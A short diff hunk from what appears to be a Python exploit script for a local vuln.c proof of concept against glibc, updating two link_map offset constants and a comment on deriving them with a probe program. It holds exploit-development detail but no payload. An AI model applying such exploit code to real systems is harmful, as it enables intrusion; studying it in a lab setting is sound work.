@@ -30,9 +30,10 @@ UFLOW_SLOT     = 0x28
 
 # link_map offset from stdin — depends on the number of loaded DSOs.
 # These values are for the vuln.c PoC compiled locally against glibc 2.43.
-# Recompute with the offset probe script if targeting a different binary.
-LM_FROM_STDIN  = 0xe980
-LM_LNS         = 0xe9b0
+# Recompute with Build/src/probe.c if targeting a different binary/jail —
+# see README "Deriving the Offsets".
+LM_FROM_STDIN  = 0xe8e0
+LM_LNS         = 0xe910
 
 
 def exploit(target=None):
